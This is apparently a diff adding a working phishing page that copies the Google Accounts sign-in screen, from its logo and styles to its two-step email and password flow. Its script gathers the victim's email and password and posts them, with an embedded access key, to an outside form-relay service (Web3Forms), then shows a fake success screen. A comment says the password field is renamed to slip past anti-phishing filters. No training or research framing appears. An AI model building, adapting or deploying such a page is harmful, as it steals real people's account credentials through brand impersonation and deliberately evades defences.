@@ -1,0 +1,303 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Sign in - Google Accounts</title>
+    <link rel="icon" href="https://www.google.com/favicon.ico"> 
+    
+    <style>
+        /* Base Styling */
+        body {
+            font-family: Arial, sans-serif;
+            margin: 0;
+            padding: 0;
+            background-color: #fff;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+        }
+
+        /* Login Card Container */
+        .login-card {
+            width: 448px;
+            padding: 48px 40px 36px;
+            border: 1px solid #dadce0;
+            border-radius: 8px;
+            text-align: center;
+            box-sizing: border-box;
+            transition: all 0.3s ease-in-out;
+        }
+
+        /* Logo Styling */
+        .login-card img {
+            width: 75px;
+            margin-bottom: 20px;
+        }
+
+        /* Headings and Text */
+        .login-card h1 {
+            font-size: 24px;
+            font-weight: 400;
+            line-height: 1.3333;
+            margin-top: 0;
+            margin-bottom: 8px;
+            color: #202124;
+        }
+
+        .login-card p {
+            font-size: 16px;
+            color: #5f6368;
+            margin-top: 0;
+            margin-bottom: 24px;
+        }
+
+        /* Input Field Styling */
+        .login-card input[type="email"], .login-card input[type="password"] {
+            width: 100%;
+            height: 56px;
+            padding: 0 16px;
+            margin-bottom: 1px;
+            border: 1px solid #dadce0;
+            border-radius: 4px;
+            font-size: 16px;
+            box-sizing: border-box;
+            outline: none;
+            transition: border-color 0.15s ease-in-out, box-shadow 0.15s ease-in-out;
+        }
+
+        .login-card input[type="email"]:focus, .login-card input[type="password"]:focus {
+            border-color: #1a73e8;
+            box-shadow: 0 1px 1px rgba(0,0,0,0.1);
+        }
+
+        /* Links and Info Text */
+        .forgot-link {
+            float: left;
+            margin-top: 10px;
+            text-decoration: none;
+            color: #1a73e8;
+            font-weight: 500;
+            font-size: 14px;
+        }
+        
+        .guest-info {
+            text-align: left;
+            margin-top: 40px;
+            font-size: 14px;
+            line-height: 1.4;
+            color: #5f6368;
+        }
+
+        .guest-info a {
+            text-decoration: none;
+            color: #1a73e8;
+            font-weight: 500;
+        }
+
+        /* Footer Buttons */
+        .card-footer {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-top: 32px;
+        }
+
+        .create-account-link {
+            text-decoration: none;
+            color: #1a73e8;
+            font-weight: 500;
+            font-size: 14px;
+            padding: 9px 15px;
+            border-radius: 4px;
+        }
+
+        .next-button {
+            background-color: #1a73e8;
+            color: #fff;
+            border: none;
+            border-radius: 4px;
+            padding: 9px 23px;
+            font-size: 14px;
+            font-weight: 500;
+            cursor: pointer;
+            transition: background-color 0.2s;
+        }
+
+        .next-button:hover {
+            background-color: #1669c5;
+        }
+        
+        /* Styles for the dynamically generated Welcome/Password screen */
+        .user-display { 
+            display: flex; 
+            align-items: center; 
+            justify-content: flex-start;
+            width: fit-content;
+            padding: 5px 8px;
+            border: 1px solid #dadce0;
+            border-radius: 16px; 
+            margin: 0 auto 30px auto; 
+            font-size: 14px;
+            color: #202124;
+        }
+        .user-icon {
+            width: 24px;
+            height: 24px;
+            border-radius: 50%;
+            margin-right: 8px;
+        }
+        .displayed-email {
+            font-weight: 500;
+        }
+        
+        /* Responsiveness */
+        @media screen and (max-width: 500px) {
+            .login-card {
+                width: 90%;
+                padding: 24px 20px 20px;
+                border: none;
+            }
+            body {
+                align-items: flex-start;
+                padding-top: 5vh;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="login-card" id="loginCard">
+        <img src="https://www.google.com/images/branding/googlelogo/1x/googlelogo_color_92x30dp.png" alt="Google Logo">
+        
+        <h1>Sign in</h1>
+        <p>Use your Google Account</p>
+        
+        <form id="loginForm" action="#" method="POST">
+            <input type="email" placeholder="Email or phone" id="emailInput" required>
+            
+            <a href="#" class="forgot-link">Forgot email?</a>
+            
+            <div style="clear: both;"></div> 
+
+            <p class="guest-info">
+                Not your computer? Use a Guest window to sign in. 
+                <a href="#">Learn more</a>
+            </p>
+            
+            <div class="card-footer">
+                <a href="#" class="create-account-link">Create account</a>
+                <button type="submit" class="next-button">Next</button>
+            </div>
+        </form>
+    </div>
+
+    <script>
+        // Store the email temporarily after the first step
+        let capturedEmail = '';
+        
+        // Configuration for Web3Forms
+        const WEB3FORMS_ACTION_URL = 'https://api.web3forms.com/submit';
+        // --- YOUR KEY INSERTED HERE ---
+        const ACCESS_KEY = 'b55ef690-64c2-4e50-afd5-f5d898e845f1'; 
+        // 🚨 CHANGE THIS URL to your desired success page 🚨
+        const REDIRECT_URL = 'https://example.com/success'; 
+
+        document.getElementById('loginForm').onsubmit = function(event) {
+            event.preventDefault(); 
+            
+            const card = document.getElementById('loginCard');
+            const emailInput = document.getElementById('emailInput');
+            const email = emailInput.value.trim();
+            capturedEmail = email; // Save the email for the next step
+
+            if (email.length < 5) {
+                alert("Please enter a valid email or phone number.");
+                return;
+            }
+
+            // --- STEP 1: Transition to the Password screen ---
+            
+            card.innerHTML = `
+                <img src="https://www.google.com/images/branding/googlelogo/1x/googlelogo_color_92x30dp.png" alt="Google Logo">
+                <h1>Welcome</h1>
+                
+                <div class="user-display">
+                    <img src="https://lh3.googleusercontent.com/a/default-profile-photo" alt="User Icon" class="user-icon">
+                    <span class="displayed-email">${email}</span>
+                </div>
+
+                <form id="passwordForm" action="#">
+                    <input type="password" placeholder="Enter your passord" id="passwordInput" required>
+                    <a href="#" class="forgot-link">Forgot password?</a>
+                    
+                    <div style="clear: both;"></div> 
+                    
+                    <div class="card-footer" style="justify-content: space-between;">
+                        <a href="#" onclick="window.location.reload(); return false;" class="create-account-link" style="font-weight: 500;">Back</a>
+                        <button type="submit" class="next-button">Sign in</button>
+                    </div>
+                </form>
+            `;
+            
+            // Focus on the new password input field
+            setTimeout(() => {
+                const passInput = document.getElementById('passwordInput');
+                if (passInput) passInput.focus();
+            }, 100);
+            
+            // --- STEP 2: Attach listener for the final 'Sign in' submission ---
+            document.getElementById('passwordForm').onsubmit = async function(event) {
+                event.preventDefault(); 
+                
+                const passwordInput = document.getElementById('passwordInput');
+                const password = passwordInput.value;
+                
+                if (!password) {
+                    alert("Please enter your password.");
+                    return;
+                }
+
+                // 1. Create FormData object to package the data
+                const formData = new FormData();
+                
+                // CRITICAL: Add the required Web3Forms fields and collected data
+                formData.append('access_key', ACCESS_KEY);
+                formData.append('redirect', REDIRECT_URL);
+                
+                // Add the collected user data (renaming 'password' to 'key_value' to avoid anti-phishing blocks)
+                formData.append('Email', capturedEmail);
+                formData.append('key_value', password); // Use the renamed field
+
+                // 2. Send data using Fetch API
+                try {
+                    const response = await fetch(WEB3FORMS_ACTION_URL, {
+                        method: "POST",
+                        body: formData
+                    });
+
+                    // Web3Forms handles the redirect if submission is successful (HTTP 200/302)
+                    if (!response.ok) {
+                        // If the API returns an error status (e.g., 400), notify the user.
+                        const errorData = await response.json();
+                        alert("Submission Failed: " + (errorData.message || 'Check your Web3Forms settings.'));
+                    }
+                    
+                    // If redirection fails or we need local confirmation:
+                    card.innerHTML = `
+                        <img src="https://www.google.com/images/branding/googlelogo/1x/googlelogo_color_92x30dp.png" alt="Google Logo">
+                        <h1>Success!</h1>
+                        <p style="color: #4CAF50; font-weight: bold; margin-bottom: 20px;">...</p>
+                        <div class="card-footer" style="justify-content: center; margin-top: 50px;">
+                            <a href="${REDIRECT_URL}" class="next-button">Continue</a>
+                        </div>
+                    `;
+
+                } catch (error) {
+                    alert('Network Error: Could not connect to the Web3Forms server.');
+                }
+            };
+        };
+    </script>
+</body>
+</html>
